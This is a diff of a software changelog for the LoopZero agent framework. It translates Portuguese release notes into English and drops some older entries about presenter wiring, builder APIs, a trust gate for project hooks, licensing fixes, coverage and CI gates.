-  `forkBeforeUserTurn` traduz turno→índice de registro, que é trabalho que o SDK não faz: `forkTranscript` aceita `beforeRecordIndex`, e um turno de usuário abrange muitos registros (mensagem, resposta, cada tool call e resultado). Os dois só coincidem numa conversa sem tools.
+  `forkBeforeUserTurn` translates turn→record index, which is work the SDK does not do: `forkTranscript` accepts `beforeRecordIndex`, and a user turn spans many records (message, response, each tool call and result). The two only coincide in a conversation without tools.
 
-- **`fromWireChunk` — o `loopzero-presenter` passa a ser alcançável a partir do wire (M70).** O presenter normaliza saída de agente num `AgentOutputEvent` canônico e entrega três presenters mais um registry. Mas seus **únicos** tradutores de origem consumiam mensagens cruas do `loopzero-sdk`, enquanto todo consumidor embarcado dirige um transport, que produz `WireChunk` — já traduzido. Não existia porta `WireChunk → AgentOutputEvent`, então a superfície que de fato recebe o stream nunca entrava no evento canônico.
+- **`fromWireChunk`: `loopzero-presenter` becomes reachable from the wire (M70).** The presenter normalizes agent output into a canonical `AgentOutputEvent` and ships three presenters plus a registry. But its **only** source translators consumed raw `loopzero-sdk` messages, while every embedded consumer drives a transport, which produces `WireChunk`, already translated. There was no `WireChunk → AgentOutputEvent` door, so the surface that actually receives the stream never entered the canonical event.
 
-  Isso não era idiossincrasia de consumidor: era estrutural, e a prova estava **aqui dentro**. O nosso próprio `server/agent/render-terminal.ts` fazia o switch em chunks de wire na mão e nunca tocava no `TerminalPresenter`. Ele agora é `WireChunk → fromWireChunk → TerminalPresenter`, e os três presenters passam a ter consumidor de produção.
+  This was not a consumer quirk: it was structural, and the proof was **right here**. Our own `server/agent/render-terminal.ts` switched on wire chunks by hand and never touched `TerminalPresenter`. It is now `WireChunk → fromWireChunk → TerminalPresenter`, and the three presenters now have a production consumer.
 
-  **Achado que a assinatura teve de admitir:** o wire não carrega o nome da tool no resultado. `tool-output-available` tem `toolCallId` e `output` e nada mais — o nome só aparece no `tool-input-available` anterior, que é por que todo consumidor que renderiza resultados mantém um mapa `callId → nome`, inclusive o que esta função substituiu. Por isso o segundo argumento existe: enfiar esse estado é honesto, inventar o nome não seria. Sem o mapa o resultado ainda mapeia e diz que o nome é desconhecido — descartá-lo perderia um resultado real.
+  **A finding the signature had to admit:** the wire does not carry the tool name in the result. `tool-output-available` has `toolCallId` and `output` and nothing else; the name only appears in the earlier `tool-input-available`, which is why every consumer that renders results keeps a `callId → nome` map, including the one this function replaced. That is why the second argument exists: threading that state through is honest, inventing the name would not be. Without the map the result still maps and says the name is unknown; discarding it would lose a real result.
 
-  O risco declarado do milestone era mapeamento inverso perdendo informação; a mitigação é o teste que enumera cada membro de `WIRE_CHUNK_TYPES` e falha em variante não mapeada — mais uma asserção anterior a ele, de que a própria lista de amostras não ficou velha.
+  The milestone's declared risk was reverse mapping losing information; the mitigation is the test that enumerates every member of `WIRE_CHUNK_TYPES` and fails on an unmapped variant, plus an assertion before it that the sample list itself has not gone stale.
 
 ### Changed
-- **A saída do terminal de agente mudou de glifos (M70).** Consequência de `render-terminal.ts` passar a usar o `TerminalPresenter` compartilhado em vez do switch próprio: `▸ tool(...)` vira `⏺ tool(...)`, `✓ resultado` vira `⎿ resultado`, `✗ erro` vira `✖ erro`. Scripts que casam nos glifos antigos precisam ser ajustados. O aviso de checkpoint continua igual e continua fora do presenter — é sinal de framework, não saída de agente, a mesma linha que o mapeamento direto traçou para HITL.
+- **The agent terminal output changed glyphs (M70).** A consequence of `render-terminal.ts` now using the shared `TerminalPresenter` instead of its own switch: `▸ tool(...)` becomes `⏺ tool(...)`, `✓ resultado` becomes `⎿ resultado`, `✗ erro` becomes `✖ erro`. Scripts that match on the old glyphs need to be adjusted. The checkpoint notice stays the same and stays outside the presenter: it is a framework signal, not agent output, the same line the direct mapping drew for HITL.
 
-- **`declareAgentShape(name, members)` publica a forma composta do agente (M69).** A camada de capability só devolvia `applyCapabilities` → um `FinalizedDraft`: `Partial<CompiledAgentOptions>` mais um array `provenance` **mutável**. Isso é a superfície de trabalho do compilador — exatamente certa para capabilities, que a enriquecem no lugar — e era a única coisa que a camada entregava de volta.
+- **`declareAgentShape(name, members)` publishes the agent's composed shape (M69).** The capability layer only returned `applyCapabilities` → a `FinalizedDraft`: `Partial<CompiledAgentOptions>` plus a **mutable** `provenance` array. That is the compiler's working surface (exactly right for capabilities, which enrich it in place) and it was the only thing the layer handed back.
 
-  Quem queria a resposta pequena ("quais tools este agente tem, em qual modelo, e quem declarou?") tinha de depender da forma inteira das opções compiladas e receber um array em que podia dar push. Os três sites de construção — `AgentBuilder`, `Agent.create` e roles vindos de disco — precisam da mesma resposta, e nenhum deveria receber o draft para obtê-la.
+  Anyone who wanted the small answer ("which tools does this agent have, on which model, and who declared them?") had to depend on the full shape of the compiled options and receive an array they could push into. The three construction sites (`AgentBuilder`, `Agent.create` and roles loaded from disk) need the same answer, and none of them should receive the draft to get it.
 
-  `{ name, tools, model, reasoningEffort, provenance }`, **congelado** (inclusive os arrays). `provenance` é o que torna a forma auditável em vez de apenas descritiva: duas capabilities podem tocar `tools`, e sem ela o leitor não sabe qual ir editar. É uma projeção de `applyCapabilities`, nunca uma segunda implementação — então herda a disciplina set-once e uma redeclaração conflitante continua falhando rápido.
+  `{ name, tools, model, reasoningEffort, provenance }`, **frozen** (arrays included). `provenance` is what makes the shape auditable instead of merely descriptive: two capabilities may touch `tools`, and without it the reader does not know which one to edit. It is a projection of `applyCapabilities`, never a second implementation, so it inherits the set-once discipline and a conflicting redeclaration still fails fast.
 
-- **`formatGoalEvent(event)` — um lugar que conhece todas as variantes de `GoalEvent` (M69).** A união tem cinco variantes e é fechada, então todo consumidor que renderiza uma run escrevia o mesmo branch default para um evento que não sabia nomear. O TypeScript tornava esse switch exaustivo *contra os tipos instalados*, que é justamente o problema: no dia em que o SDK acrescenta uma sexta variante numa minor, cada switch fica silenciosamente não-exaustivo em runtime e continua compilando.
+- **`formatGoalEvent(event)`: one place that knows every `GoalEvent` variant (M69).** The union has five variants and is closed, so every consumer that renders a run wrote the same default branch for an event it could not name. TypeScript made that switch exhaustive *against the installed types*, which is exactly the problem: the day the SDK adds a sixth variant in a minor, every switch becomes silently non-exhaustive at runtime and keeps compiling.
 
-  Exaustivo-seguro tem duas metades, e o helper tem as duas: uma asserção `never` em tempo de compilação, que quebra o build **aqui** — no único arquivo que afirma conhecer todas — quando uma variante entra; e um fallback de runtime, para o caso de um evento vindo de uma minor à frente dos tipos instalados. Um caminho de renderização que lança nesse evento transforma uma minor do SDK numa UI quebrada; e uma linha que finge entendê-lo é pior, porque ninguém percebe.
+  Exhaustive-safe has two halves, and the helper has both: a compile-time `never` assertion, which breaks the build **here** (in the only file that claims to know them all) when a variant is added; and a runtime fallback, for an event coming from a minor ahead of the installed types. A rendering path that throws on that event turns an SDK minor into a broken UI; and a line that pretends to understand it is worse, because nobody notices.
 
-  O milestone permitia marcar a união publicada como **aberta** em vez disso. Recusado: uma união aberta torna o branch default **obrigatório**, que é o oposto do efeito pretendido — o consumidor deixar de escrevê-lo.
+  The milestone allowed marking the published union as **open** instead. Rejected: an open union makes the default branch **mandatory**, which is the opposite of the intended effect (the consumer no longer having to write it).
 
-- **O `AgentBuilder` ganha `.tools([...])` e `.when(cond, fn)` (M69).** A cadeia só expunha `.tool()` singular, então um conjunto de tools **computado em runtime** — o caso normal, já que quais tools o agente tem depende de sandbox mode, perfil de superfície e trust — não podia ser expresso nela. O contorno medido era um fold por fora:
+- **`AgentBuilder` gains `.tools([...])` and `.when(cond, fn)` (M69).** The chain only exposed the singular `.tool()`, so a tool set **computed at runtime** (the normal case, since which tools the agent has depends on sandbox mode, surface profile and trust) could not be expressed in it. The measured workaround was a fold from outside:
 
   ```ts
   allTools.reduce((acc, tool) => acc.tool(tool), chain)
   ```
 
-  Ele funciona e **perde o type-state**: a união de nomes acumulada colapsa, e `InferAgentToolNames` deixa de ver os literais de que o cliente gerado é feito. A escotilha existia e custava exatamente a garantia pela qual o builder existe. (Detalhe medido ao escrever o teste de equivalência: o fold nem compila sem anotar o acumulador à mão — ele não era só verboso, precisava ser ajudado a passar pela inferência que estava destruindo.)
+  It works and **loses the type-state**: the accumulated name union collapses, and `InferAgentToolNames` no longer sees the literals the generated client is made of. The escape hatch existed and cost exactly the guarantee the builder exists for. (A detail measured while writing the equivalence test: the fold does not even compile without annotating the accumulator by hand. It was not just verbose, it had to be helped through the very inference it was destroying.)
 
-  `.tools([...])` acumula a união dos nomes e **anexa**, nunca substitui; lista vazia é no-op tipado (`never` some da união em vez de alargá-la para `string`). O mesmo guard de run-context do `.tool()` singular vale para a lista inteira — uma API em lote que aceita calada o que a unitária recusa seria o caminho documentado para burlar a checagem.
+  `.tools([...])` accumulates the name union and **appends**, never replaces; an empty list is a typed no-op (`never` drops out of the union instead of widening it to `string`). The same run-context guard as the singular `.tool()` applies to the whole list: a batch API that silently accepts what the single one refuses would be the documented way to bypass the check.
 
-  `.when(condition, fn)` cobre a outra metade: `.use(preset)` compõe uma sub-cadeia inteira mas não permite **pular um elo no meio**. A condição é um `boolean` já computado, nunca um predicado com acesso a contexto — um predicado convidaria lógica de negócio para dentro da cadeia de autoria. Em `false` o branch **não é invocado** e nada do que veio antes é perdido.
-- **O gate de confiança do `settingSources` — escrito e testado, mas ainda NÃO ligado (M68, em curso).** `packages/agents/src/bridge/setting-sources-gate.ts` publica `SettingSourcesSelection`, `ProjectSettingsGrant`, `SettingSourceCapability`, `UntrustedSettingSourceError` e `resolveSettingSources()`. A assimetria é o desenho: `user` (que lê `~/.loopzero/`, a máquina do operador) é um booleano; `project` (que lê `<cwd>/.loopzero/`, **incluindo `hooks.json`, que executa shell**) exige uma `TrustPosture` como evidência. Omitir uma raiz é não habilitá-la, nunca "habilitar sem gate" — a mesma assimetria que o SDK documenta em `TrustPostureInput.envOverride`. Pedir `project` sem a posture **lança** em vez de ignorar (ADR 0064): ignorar deixaria o produto rodando acreditando que os hooks do repositório estão ativos, que é falha silenciosa do lado errado. **Ressalva importante: a `SettingSourcesCapability` ainda é pass-through cru**, então o gate existe e não está no caminho de construção — o M68 ainda não protege nada. Ligá-lo é a task T4. (ADR 0063/0064/0065)
-- **O vocabulário de confiança do SDK atravessa `loopzero-agents` (M68, em curso).** `TrustLevel`, `TrustSource`, `TrustPosture` e `TrustPostureInput`. Eles são o pré-requisito do gate que o M68 está construindo: o source `project` de `settingSources` — que liga hooks executores de shell vindos do diretório de trabalho — passará a exigir uma `TrustPosture` como evidência, em vez de aceitar um literal de string. Uma API que exige um valor cujo **tipo** o consumidor não consegue nomear é inutilizável: ele redeclararia a forma à mão, e uma segunda declaração de um contrato de segurança diverge da primeira em silêncio. Fecha, para estes quatro, a lacuna de cobertura de tipos que o ADR 0061 declarou honestamente — o gate ROOT-BAR enumera `Object.keys` do namespace e por construção não enxerga `export type`. (ADR 0063)
-
-### Changed
-
-- **`loopzero-http` deixa de depender de `loopzero-agents` — a direção que a regra G1 sempre declarou (backlog B-M67-21).** `LoopZeroApp` alcançava a camada de agentes com um `import()` dinâmico, o que punha o pacote de agentes no manifest do http e invertia a direção que `system-design-guardrails.md` § G1 fixa em uma linha: *"`loopzero-http` does NOT import `loopzero-agents` (agents depends on http, not the reverse)"*. Nada verificava essa metade da regra — a outra metade tem guarda desde o M79 — então a violação viveu em `src/app.ts` através de todas as revisões que já rodaram lá.
-
-  O custo era concreto: o peer forçava o pnpm a auto-instalar a cópia **publicada** de `loopzero-agents` ao lado do irmão do workspace, que por sua vez trazia `loopzero-http` e `loopzero-presenter` publicados. Três cópias de pacotes que este repositório constrói, na própria árvore de produção.
-
-  **"Dinâmico" e "opcional" nunca foram escapatória.** Eles mudam *quando* o módulo é necessário, nunca *se* o pacote depende dele: o manifest declarava o peer, e é sobre o manifest que o gerenciador age.
-
-  A correção inverte em vez de satisfazer. `LoopZeroAppOptions.agentRuntime` declara a fatia da camada de agentes que o `LoopZeroApp` precisa, e o chamador a fornece — DIP com wiring na raiz de composição. Quem passa `agents` sem `agentRuntime` recebe `HttpDecoratorsConfigError` nomeando a opção e mostrando a linha de wiring; a alternativa seria montar zero rotas e reportar boot bem-sucedido.
-
-  Medido: as três cópias publicadas saem da árvore de produção, e `KNOWN_DUPLICATES` encolhe para vazio — o guarda pediu isso sozinho, na direção "desapareceu" que o docblock dele prometia.
-
-  **Mudança de contrato para quem monta agentes via `LoopZeroApp` diretamente:** `agents: [...]` agora exige `agentRuntime: { generateAgentRoutes, createSdkAgentStream }`. Apps que usam o framework `loopzero` não são afetados.
-
-- **O peer opcional `loopzero-studio` passa a `^0.2.0`.** O `0.2.0` é o primeiro release do studio que declara peers alcançáveis: ele exigia `loopzero-agents@^0.39.0` e `loopzero-sdk@^3.8.0` — sete majors e uma major atrás do que este repositório publica — então **nenhuma instalação conseguia satisfazê-lo**, e o `pnpm install` daqui avisava `unmet peer` a cada run. Depois do bump os avisos desaparecem.
-
-  O studio também passou a declarar `license: Apache-2.0` e a embarcar o texto no tarball (getloopscale/loopzero-studio#13), fechando a segunda das três violações que o [#213](https://github.com/getloopscale/loopzero/issues/213) mediu.
-- **O piso do `loopzero-sdk` passa a ser `^4.49.0` — consumidores precisam de `loopzero-sdk >= 4.49.0` (M67).** Isto é mudança de contrato de **instalação**: `loopzero` e `loopzero-presenter` publicam o SDK como `peerDependency`, então um app pinado abaixo de 4.49.0 passa a falhar a resolução de peer. O piso não é preferência — é a menor versão publicada em que a família config/trust/wiring existe. Medido por download e `grep` no `dist/` de cada tarball: 4.40.0 tem 0 dos 7 símbolos, 4.45.0 tem 1, 4.47.0 tem 4, 4.48.0 tem 6, **4.49.0 tem 7**. Efeito colateral a favor de quem atualiza: 4.41.1 e 4.42.1 corrigem containment de imports `@path` e de symlink — ficar em 4.40.0 era permanecer exposto às duas. (ADR 0060)
-- **O `loopzero-presenter` passa a ser testado contra o range que declara.** Ele declarava peer `^4.40.0` e dev `^3.8.0`: sua suíte verde exercitava uma major que não podia conter o que o peer prometia. Medido durante o milestone — o workspace de fato carregava duas cópias do SDK, 4.40.0 e 3.8.0. (ADR 0062)
-
-### Added
-- **A família config/trust/wiring do SDK atravessa `loopzero-agents` (M67).** `foldLayers`, `verifyLayerOrdering`, `applySecurityFloor`, `resolveTrustPosture`, `auditEnvReachability`, `recordWiring`, e os tipos `WiredEntity` e `ToolResultContentBlock`. O M63 declarou esta fronteira fechada; ela não estava, e o consumidor real quebrou a própria regra inquebrável **seis vezes em produção** para alcançar exatamente esta família. Uma equipe que quebra a própria regra em vez de reimplementar é o sinal mais forte de que a porta, não a vontade, era o que faltava.
-- **O gate de cobertura passa a exigir veredito para a barra root do SDK** (`packages/agents/tests/unit/root-bar-coverage.test.ts`). A omissão sobreviveu a **nove minors consecutivas** porque o gate existente enumera os 31 *subpaths* e estes símbolos vivem no entry `.`, que nenhum gate cobria — o instrumento tinha escopo mais estreito que a propriedade que afirmava. Os 84 valores da barra root agora têm decisão escrita: 28 `in` verificados por identidade referencial, 56 `out` com motivo. (ADR 0061)
-- **Três primitivas de sessão e uma de sandbox passam a atravessar**, trazidas pelo piso novo: `classifySessionArtifact` + `SessionArtifact` e `atomicWriteTempTarget` (`/persistence`), `writableRootsFor` (`/sandbox`), `assertSecureModes` (`/auth`). `classifySessionArtifact` merece nota: o roadmap previa **escrevê-la** sob outro nome, e ela já existia no SDK — a descoberta veio do ciclo DISCOVER e evitou uma reimplementação.
-
-### Fixed
-
-- **O helper de build dos testes decidia por chamada, e a janela expirava no meio da suíte (backlog B-M72-01).** `tests/unit/r3a-emitted-bundle-node-free.test.ts` e `tests/smoke/import-validation.test.ts` falhavam de forma intermitente na suíte completa e passavam sempre isolados — três ocorrências medidas, uma delas com `dist/cli/index.js` simplesmente **ausente**.
-
-  A causa foi **capturada, não inferida**: um watcher no diretório mais um snapshot de `ps` no instante do sumiço mostraram `pnpm --filter loopzero build` → `tsup`, disparado pelo helper compartilhado. O `tsup` limpa o diretório de saída antes de escrever, então todo leitor em voo via um `dist/` faltando ou parcial.
-
-  **O docblock do helper já nomeava essa corrida** e o mutex dele foi escrito para ela — mas o mutex serializa **escritores entre si**, e essa nunca foi a falha. `hasFreshBuild()` era avaliado por **chamada**, contra uma janela de 10 minutos, e uma run completa leva mais ou menos isso: dois chamadores da mesma run recebiam respostas diferentes, e o mais tardio reconstruía debaixo do mais cedo. Os quatro leitores estavam dentro do protocolo o tempo todo — o guarda é que tinha escopo mais estreito que a propriedade que aparentava proteger.
-
-  A decisão passa a ser **uma por processo**. Verificado com o mesmo instrumento que pegou o culpado: **zero desaparecimentos** onde antes havia um por run.
-- **O gate `License compliance` chamava um script que não existia — e nunca verificou uma única licença (backlog B-M67-13).** `scripts/check-licenses.mjs` foi deletado dentro de `efe63edf` ("Release v0.4.0"), um commit grande o bastante para a perda passar despercebida; o `package.json` e o job de CI continuaram chamando, e o resultado era `MODULE_NOT_FOUND` a cada run. Restaurado com a política original verbatim, e com a **decisão** extraída como função pura sobre um conjunto injetado — a forma anterior embrulhava `execSync` na mesma lógica e só dava para exercitar ponta-a-ponta, então um defeito no tratamento de expressões SPDX teria sido invisível.
-
-  Assim que voltou a rodar, encontrou **quatro pacotes de produção sem licença declarada**. Um é de terceiro (`khroma@2.1.0`, que traz o arquivo `license` MIT e só esquece o campo do manifest); **os outros três são nossos** — `loopzero-agents@1.0.0`, `loopzero-sdk-pty@0.3.0` e `loopzero-studio@0.1.0`, todos publicados sem `license` enquanto os repos de origem são Apache-2.0. Um pacote npm sem esse campo é all rights reserved para quem instala: a concessão viaja no artefato, não no GitHub.
-
-  `packages/agents` passa a declarar `Apache-2.0` na fonte. Os demais precisam de republish nos repos irmãos, e o `loopzero-agents@1.0.0` **não tem conserto** — tarballs npm são imutáveis, e aquela cópia só sai da árvore quando o `loopzero-studio` parar de puxá-la.
-
-### Fixed
-- **O `Bundle budget` nunca mediu um bundle (backlog B-M67-14).** O default do `BUNDLE_FIXTURE` era a **raiz do monorepo**, que não é uma app LoopZero: o `npx loopzero build` não tinha o que buildar, o `|| true` engolia a falha, e o gate saía 2 com *"build output not found"* — um orçamento sob o qual ninguém nunca esteve, nem por cima nem por baixo. O docblock do próprio teste já dizia a intenção correta (*"runs `loopzero build` against fixtures/template-default"*); só o código discordava.
-
-  Todos os testes existentes passavam `BUNDLE_FIXTURE` explicitamente, então nenhum jamais exercitou o default — a lacuna que deixou isso sobreviver. Um teste novo fixa a propriedade: o diretório que o script escolhe sozinho tem de ser uma app de verdade (`package.json` + `app/` + `loopzero.config.ts`).
-
-  O script também parou de descartar a evidência: ele guarda a saída do build e a imprime quando os assets não aparecem, em vez de reportar só o sintoma. Primeira medição real: **223 KB gzipped contra orçamento de 350 KB**.
-
-### Fixed
-- **A cobertura passou a medir o que o nome promete: 62,73% → 84,96%, sem escrever um único teste (backlog B-M67-20).** O `vitest.config.ts` da raiz rodava **apenas** `tests/**` e contava cobertura de **todos** os `packages/*/src/**`: os **216 arquivos de teste** sob `packages/*/tests/**` nunca entravam no numerador enquanto os fontes que eles cobrem ficavam no denominador. `agents/src/auth` aparecia em 0% embora tenha quatro suítes que passam — e eu estive a um passo de escrever testes redundantes para ele.
-
-  O run agora declara `projects` e agrega as quatro suítes: **5 697 testes** contra 4 236, e o gate sai **exit 0**. O limiar de 80% nunca esteve errado; a medição estava.
-
-  Isso exigiu subir `packages/{presenter,agents,http}` de `vitest@^3.2.6` para `^4.1.9` — medido pacote a pacote antes de comprometer. A migração custou dois defeitos, e **os dois eram reais**: um teste que estourava 5 s importando o eslint (o custo é de import, não de asserção), e o fixture `decorator-fullstack` que **não tinha `package.json`** apesar de estar no `pnpm-workspace.yaml`, de modo que nada linkava o `loopzero-http` que ele consome. O vitest 3 escondia ambos.
-
-### Fixed
-- **A suíte inteira ficou verde: 4237 testes passando, zero falhando.** O último vermelho era o guarda `ci-workflow.test.ts`, que fixava a matriz de Node como literal `[20, 22]` e portanto **segurava** a perna que o produto recusa em runtime — nono caso, nesta sessão, de um guarda que congelou o literal em vez da propriedade e passou a impedir em vez de proteger. Passa a afirmar coerência com `engines.node`.
-
-  Com isso, o `Coverage gate` passou a reportar um número pela primeira vez — e o número está errado. O `vitest.config.ts` da raiz roda **apenas** `tests/**` mas conta cobertura de **todos** os `packages/*/src/**`: os **216 arquivos de teste** que vivem sob `packages/*/tests/**` nunca executam nesse run, enquanto os fontes que eles cobrem entram no denominador. `agents/src/auth` aparece em 0% embora tenha quatro suítes de teste que passam.
-
-  Registrado como B-M67-20 **com a causa corrigida antes de qualquer teste ser escrito**: subir de 62% sem consertar a medição seria mover um número que mede a coisa errada. Achado colateral: `packages/{agents,http,presenter}` usam `vitest@^3.2.6` contra `^4.1.9` na raiz, e o provider 4.x quebra no runner 3.x — qualquer unificação esbarra nisso primeiro.
-
-### Removed
-- **A perna Node 20 da matriz de testes (backlog B-M67-19).** Todo manifest declara `engines.node: ">=22.12.0"`, e a CLI não apenas avisa — ela **recusa**: `[loopzero preflight] loopzero requires node >= 22.12.0 (you are running v20.20.2)`. A perna exercitava uma configuração que o produto explicitamente não suporta, e todo teste que invoca a CLI falhava lá por desenho.
-
-  Só apareceu agora porque esses testes morriam antes, no `pnpm exec loopzero` que não resolvia o bin. Corrigir a resolução deixou a CLI executar, e o piso de engine ficou visível — a terceira vez neste ciclo que uma correção faz a falha **mudar de lugar** e revelar a real. Restaurar uma segunda versão exige antes decidir suportá-la.
-
-### Added
-- **A política de branch protection virou artefato versionado e verificável (backlog B-M67-10).** `CLAUDE.md` § 4 e `git-safety.md` § 1 dizem a mesma coisa duas vezes: o hook local garante que o trabalho **nasce** em `workspace`; a branch protection é o que torna o **PR obrigatório**. Este repositório tem a primeira garantia e não a segunda — um `git push origin main` funciona hoje. A política pretendida vivia só na prosa de um issue, e prosa não se compara com a realidade.
-
-  `.github/branch-protection.json` guarda a spec; `pnpm protect:branches` compara com a API e **só escreve com `--apply`** — aplicar proteção é mudança administrativa num repositório compartilhado, nunca efeito colateral de rodar uma ferramenta. 11 testes cobrem a spec e o comparador, incluindo deriva nas **duas** direções: um check exigido no servidor que ninguém pôs na spec é uma regra que ninguém revisou.
-
-  `required_status_checks.contexts` começa **vazio de propósito**: exigir um check que não passa converte um gate ausente num gate travado, e este ciclo passou o dia removendo gates impossíveis por construção. `workspace` fica fora — protegê-la quebraria a branch que as regras mandam usar.
-
-- **Uma guarda para cópias publicadas dos nossos próprios pacotes na árvore de produção (backlog B-M67-03).** O `loopzero-studio@0.1.0` arrasta `loopzero-agents@1.0.0` e `loopzero-http@1.0.0` — duas versões do mesmo contrato na mesma árvore, onde os testes exercitam uma e o consumidor pode alcançar a outra. É a generalização do defeito que o ADR 0062 registrou para o SDK, e a origem da única violação de licença do #213 sem conserto por republish.
-
-  A guarda **não exige zero** — exigir zero seria vermelho por default, já que a correção é a migração do studio, sete majors em outro repositório. Ela afirma sobre **mudança**: uma duplicata nova falha, e quando o studio migrar o teste também falha, pedindo que a lista encolha. Nenhuma isenção sobrevive ao motivo dela.
-
-### Added
-- **Um preflight que recusa um release que a credencial não consegue terminar (backlog B-M67-08).** O release do M67 rodou inteiro — build, versão, tag, GitHub release — e morreu no último passo com `E404 … PUT`. Nada foi publicado, enquanto o `main` ficou com tag e CHANGELOG afirmando três versões novas.
-
-  **A causa era a forma da credencial, não a autoridade dela.** O token vinha como variável de ambiente `npm_config_//registry.npmjs.org/:_authToken=…`: o npm honra essa forma em **leituras** — `whoami` e `owner ls` funcionavam — e não a aplica no caminho de **escrita**. O `PUT` saía anônimo, e o registry responde escrita não autenticada com **404 em vez de 403**, para não vazar se o pacote existe. É o mesmo status para "você não pode" e "você não é ninguém", e foi exatamente o que tornou o diagnóstico errado tão fácil.
-
-  O gate verifica o que de fato falhou: se a credencial está no caminho de escrita. Ele **não** tenta inferir autoridade — a primeira versão tentava, via `npm access list packages <nome>`, um endpoint de org enquanto `getloopscale` é usuário, e devolvia 403 para qualquer token. Um gate cujo oráculo não distingue a falha que ele filtra produz vereditos confiantes e errados.
-
-### Fixed
-- **Um guarda afirmava sobre um arquivo que o `.gitignore` exclui (backlog B-M67-18).** `cli-env-wiring.test.ts` verificava que a fixture `zero-config-env` tem um `.env` com `OPENROUTER_API_KEY` — mas esse `.env` é gitignored, e corretamente: um repositório que começa a commitar `.env` perde o hábito que mantém os reais fora. O guarda passava nesta máquina, onde uma execução anterior deixara o arquivo, e falhava em **todo checkout limpo**. Um guarda que depende de estado não rastreado não verifica o repositório, verifica a máquina.
-
-  O `.gitignore` já dizia qual era a forma pretendida — a linha 26 carrega a negação `!.env.example`; o template só nunca tinha sido escrito. Criado, e o guarda passa a afirmar sobre ele. Um segundo teste garante que os valores do template continuem obviamente falsos, já que ele é o único arquivo commitado desta fixture e portanto o único lugar onde uma credencial real poderia aterrissar em silêncio.
-
-### Fixed
-- **O build da fixture passa a invocar a CLI pelo caminho resolvido, em vez de pedir ao gerenciador de pacotes que a encontre (backlog B-M67-17).** `pnpm exec loopzero build` falhou em CI por três runs seguidos com `ERR_PNPM_RECURSIVE_EXEC_FIRST_FAIL Command "loopzero" not found`, enquanto passava localmente **com o mesmo pnpm** (9.15.0, fixado por `packageManager`) e o mesmo lockfile — verificado, inclusive que o `--frozen-lockfile` está em dia. O shim existe na fixture nos dois lados, então a diferença nunca foi o artefato: era a **resolução**, e o erro a nomeia.
-
-  `pnpm exec` (e o `npx` equivalente no `check-bundle-budget.sh`) é uma indireção cujo único trabalho é localizar um binário cujo caminho este repositório já conhece. Removê-la elimina o modo de falha **por construção**, não por palpite. A única possibilidade que resta — a CLI não estar buildada — virou uma frase acionável em vez de um `Command not found`.
-
-### Fixed
-- **O helper que builda a fixture parou de descartar a explicação do build (backlog B-M67-17).** `buildTemplateDefaultOnce()` roda `pnpm exec loopzero build` com `stdio: 'pipe'` e não capturava nada no erro, então uma falha chegava ao log como `Error: Command failed: pnpm exec loopzero build` e mais nada. O teste falha em CI e passa localmente, e por três runs consecutivos a única informação disponível era que tinha falhado.
-
-  É o mesmo defeito de oráculo do `check-bundle-budget.sh` e do `pnpm-11-compat`: o gate joga fora a evidência e reporta o sintoma. Passa a re-lançar com `stdout`/`stderr` anexados. A causa continua desconhecida **de propósito** — ela não reproduz aqui, e inventar uma correção plausível para um defeito que não se reproduz é o oposto de consertar.
+  `.when(condition, fn)` covers the other half: `.use(preset)` composes a whole sub-chain but does not allow **skipping a link in the middle**. The condition is an already-computed `boolean`, never a predicate with access to context, since a predicate would invite business logic into the authoring chain. On `false` the branch **is not invoked** and nothing that came before is lost.
+- **The `settingSources` trust gate: written and tested, but NOT wired in yet (M68, in progress).** `packages/agents/src/bridge/setting-sources-gate.ts` publishes `SettingSourcesSelection`, `ProjectSettingsGrant`, `SettingSourceCapability`, `UntrustedSettingSourceError` and `resolveSettingSources()`. The asymmetry is the design: `user` (which reads `~/.loopzero/`, the operator's machine) is a boolean; `project` (which reads `<cwd>/.loopzero/`, **including `hooks.json`, which executes shell**) requires a `TrustPosture` as evidence. Omitting a root means not enabling it, never "enabling without a gate", the same asymmetry the SDK documents in `TrustPostureInput.envOverride`. Asking for `project` without the posture **throws** instead of ignoring (ADR 0064): ignoring would leave the product running in the belief that the repository's hooks are active, which is a silent failure on the wrong side. **Important caveat: `SettingSourcesCapability` is still a raw pass-through**, so the gate exists and is not on the construction path: M68 does not protect anything yet. Wiring it in is task T4. (ADR 0063/0064/0065)
+- **The SDK's trust vocabulary crosses `loopzero-agents` (M68, in progress).** `TrustLevel`, `TrustSource`, `TrustPosture` and `TrustPostureInput`. They are the prerequisite for the gate M68 is building: the `project` source of `settingSources` (which turns on shell-executing hooks coming from the working directory) will require a `TrustPosture` as evidence, instead of accepting a string literal. An API that requires a value whose **type** the consumer cannot name is unusable: the consumer would redeclare the shape by hand, and a second declaration of a security contract silently diverges from the first. For these four, it closes the type coverage gap ADR 0061 honestly declared: the ROOT-BAR gate enumerates the namespace's `Object.keys` and by construction cannot see `export type`. (ADR 0063)
 
 ### Changed
-- **O gate de auditoria de dependências passa a declarar os dois escopos, em vez de medir um só em silêncio (backlog B-M67-11).** `check:audit` rodava `pnpm audit --prod --audit-level=high` e mais nada. A escolha é defensável — um CVE `high` numa dep de produção viaja para todo consumidor do framework, um no `eslint` não — mas nunca tinha sido **declarada**, então o número do lado dev simplesmente não era medido. Medido pela primeira vez: `--prod` dá 6 advisories e **zero high**; a árvore completa dá 23 com **16 high**, todas de complexidade algorítmica / DoS dentro de ferramenta de build.
 
-  A assimetria agora é explícita: produção **bloqueia**, dev é **reportado** com número e motivo num `::warning::` que o GitHub renderiza no PR. Dev não bloqueia porque as 16 chegam transitivamente e dependem de release upstream — bloquear deixaria o gate permanentemente vermelho, que é a falha que este ciclo passou o dia desfazendo. Não bloquear nunca pode significar não saber.
+- **`loopzero-http` no longer depends on `loopzero-agents`, the direction rule G1 always declared (backlog B-M67-21).** `LoopZeroApp` reached the agent layer with a dynamic `import()`, which put the agents package in the http manifest and inverted the direction `system-design-guardrails.md` § G1 fixes in one line: *"`loopzero-http` does NOT import `loopzero-agents` (agents depends on http, not the reverse)"*. Nothing checked that half of the rule (the other half has had a guard since M79), so the violation lived in `src/app.ts` through every review that ever ran there.
 
-### Removed
-- **`drizzle-kit`, `drizzle-orm` e `postgres` das devDependencies da raiz.** Estavam ali para o job `e2e-postgres-templates`, removido acima; com ele fora, os três ficaram sem consumidor. As referências que sobram no código são **template strings** — `import { eq } from 'drizzle-orm'` que o `generate-resource` **emite** para a app do usuário, e um `assertBinExists(cwd, 'drizzle-kit')` que checa o `cwd` **do consumidor**, não o nosso. Nenhum `import` real no repositório. As entradas correspondentes em `knip.ignoreDependencies` saíram junto, porque um ignore de algo que já não existe é ruído que sobrevive a quem o entendia.
